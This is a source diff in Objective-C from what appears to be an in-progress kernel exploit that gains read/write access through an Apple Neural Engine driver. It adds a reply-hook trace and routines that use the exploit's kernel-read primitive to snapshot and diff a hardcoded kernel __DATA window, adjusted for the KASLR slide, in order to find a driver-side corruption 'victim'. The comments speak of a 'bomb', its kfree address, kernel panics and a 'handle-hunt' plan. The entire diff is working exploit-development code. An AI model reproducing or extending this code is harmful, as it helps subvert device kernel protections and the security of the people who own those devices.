@@ -43,6 +43,17 @@ static const NSTimeInterval kKeepAlivePingIntervalSeconds = 5.0;
 // user-initiated queue (sources spawn nothing -- unlike the utility-queue
 // block panic #8 proved never gets scheduled under memory pressure).
 static const NSTimeInterval kWatchdogIntervalSeconds = 1.0;
+// beta47 instrument B (handle-hunt candidate 2 recon):
+// docs/plan-handle-hunt.md. The family-B bomb's kfree address is a static
+// __DATA pointer (KC base + 0x4883558, the all-zero region between
+// metaClass symbols; smear family 0xb887368-0xb887958). Snapshot the whole
+// link-VA window 0xfffffe000b887000-0xfffffe000b887a00 twice inside begin
+// (S1 after the _primitives switch, S2 after rehint); every non-zero qword
+// and the S1->S2 diff shows what the carrier's redirect engine writes
+// driver-side, and when. Device VA = link VA + self.slide.
+static const uint64_t kSmearWindowLinkStart = 0xfffffe000b887000ULL;
+static const uint64_t kSmearWindowLinkEnd = 0xfffffe000b887a00ULL;
+static const NSUInteger kSmearLogCap = 40;
 static const uint64_t kBulkSessionLimitMilliseconds =
     30ULL * 60ULL * 1000ULL;
 #if !KRW_SETUP_ONLY
@@ -144,6 +155,9 @@ static NSData *BulkHostStatisticsCacheCopy(
 - (void)stopKeepAlivePing;
 - (void)startWatchdog;
 - (void)stopWatchdog;
+- (nullable NSMutableData *)smearSnapshotWithTag:(NSString *)tag
+                                        previous:(nullable NSMutableData *)
+                                            previous;
 - (BOOL)waitForBulkReadDataPointer:(uint64_t)value
                              error:(NSError **)error;
 #if !KRW_SETUP_ONLY
@@ -484,6 +498,12 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         .write = KRWSessionWrite,
     };
 
+    // beta47 instrument B (S1): the smear-window baseline, right after the
+    // primitives switch. S2 lands after rehint; the diff timestamps the
+    // driver-side victim write (docs/plan-handle-hunt.md).
+    NSMutableData *smearS1 = [self smearSnapshotWithTag:@"S1"
+                                               previous:nil];
+
     // Keep-alive queue created + pre-warmed HERE, before carrier prep and
     // the first ANE load: panic #16 showed the keep-alive source (armed in
     // startKeepAlivePing after the freeze load) never fired -- its worker
@@ -530,10 +550,22 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         __strong typeof(weakSelf) self = weakSelf;
         [self emit:line];
     };
+    // beta47 instrument A (candidate 1): arm the connection reply hook's
+    // trace. The hook was installed in startForTarget; carrier-prep replies
+    // forwarded silently before this point (trace nil), post-begin replies
+    // are the sample -- a nonzero handle on any err=53 reply is the answer.
+    __weak typeof(self) replyTraceSelf = self;
+    [_transport setReplyTraceBlock:^(NSString *line) {
+        [replyTraceSelf emit:line];
+    }];
+    [self emit:[NSString stringWithFormat:@"KRW REPLY HOOK %@",
+        [_transport replyHookStatus]]];
     // Re-send the session hint with the trace block live: the carrier-prep
     // loads (seq 1-159) fired the first hint silently (beta23: zero HINT
     // lines despite the hook being in the load path).
     [_transport rehintSession];
+    // beta47 instrument B (S2): the post-rehint snapshot; DIFF against S1.
+    (void)[self smearSnapshotWithTag:@"S2" previous:smearS1];
     // 1 s watchdog: the late store can land between reads; the gap restore
     // keeps the gap safe, the watchdog catches damage within one poll.
     [self startWatchdog];
@@ -960,6 +992,79 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     return [self fail:[NSString stringWithFormat:
         @"bulk pointer verification did not converge expected=%@",
         KRWHex64(_bulk.currentData)] code:85 error:error];
+}
+
+// beta47 instrument B: read the smear-family static __DATA window (link VA
+// kSmearWindowLinkStart..End, device = link + slide) and log every non-zero
+// qword (capped) plus the diff against `previous`. All-zero on both
+// snapshots = the driver-side victim is NOT in this window (verdict tree:
+// candidate 3, table walk). Read failure logs and returns the (partial)
+// buffer so the S2 call still diffs what it can.
+- (nullable NSMutableData *)smearSnapshotWithTag:(NSString *)tag
+                                        previous:(nullable NSMutableData *)
+                                            previous {
+    const size_t length =
+        (size_t)(kSmearWindowLinkEnd - kSmearWindowLinkStart);
+    const size_t qwordCount = length / sizeof(uint64_t);
+    NSMutableData *snapshot = [NSMutableData dataWithLength:length];
+    const uint64_t base = kSmearWindowLinkStart + self.slide;
+    NSError *error = nil;
+    if (![self bulkReadAtAddress:base output:snapshot.mutableBytes
+                            size:length error:&error]) {
+        [self emit:[NSString stringWithFormat:@"KRW SMEAR %@ read failed %@",
+            tag, error.localizedDescription ?: @"unknown"]];
+    } else {
+        const uint64_t *qwords = (const uint64_t *)snapshot.bytes;
+        NSUInteger nonzero = 0;
+        NSUInteger logged = 0;
+        for (size_t index = 0; index < qwordCount; ++index) {
+            uint64_t value = qwords[index];
+            if (value == 0) continue;
+            ++nonzero;
+            if (logged < kSmearLogCap) {
+                [self emit:[NSString stringWithFormat:
+                    @"KRW SMEAR %@ +0x%03zx=%016llx", tag,
+                    index * sizeof(uint64_t), (unsigned long long)value]];
+                ++logged;
+            }
+        }
+        if (nonzero == 0) {
+            [self emit:[NSString stringWithFormat:
+                @"KRW SMEAR %@ all-zero (%lu qwords)", tag,
+                (unsigned long)qwordCount]];
+        } else if (logged < nonzero) {
+            [self emit:[NSString stringWithFormat:
+                @"KRW SMEAR %@ capped at %lu of %lu", tag,
+                (unsigned long)kSmearLogCap, (unsigned long)nonzero]];
+        }
+        if (previous) {
+            if (previous.length != length) {
+                [self emit:[NSString stringWithFormat:
+                    @"KRW SMEAR DIFF %@ skipped (baseline length %lu)", tag,
+                    (unsigned long)previous.length]];
+            } else {
+                const uint64_t *before = (const uint64_t *)previous.bytes;
+                NSUInteger changes = 0;
+                for (size_t index = 0; index < qwordCount; ++index) {
+                    uint64_t old = before[index];
+                    uint64_t now = qwords[index];
+                    if (old == now) continue;
+                    ++changes;
+                    if (changes <= kSmearLogCap) {
+                        [self emit:[NSString stringWithFormat:
+                            @"KRW SMEAR DIFF +0x%03zx %016llx -> %016llx",
+                            index * sizeof(uint64_t),
+                            (unsigned long long)old,
+                            (unsigned long long)now]];
+                    }
+                }
+                [self emit:[NSString stringWithFormat:
+                    @"KRW SMEAR DIFF %@ done changes=%lu", tag,
+                    (unsigned long)changes]];
+            }
+        }
+    }
+    return snapshot;
 }
 
 - (BOOL)bulkReadAtAddress:(uint64_t)address
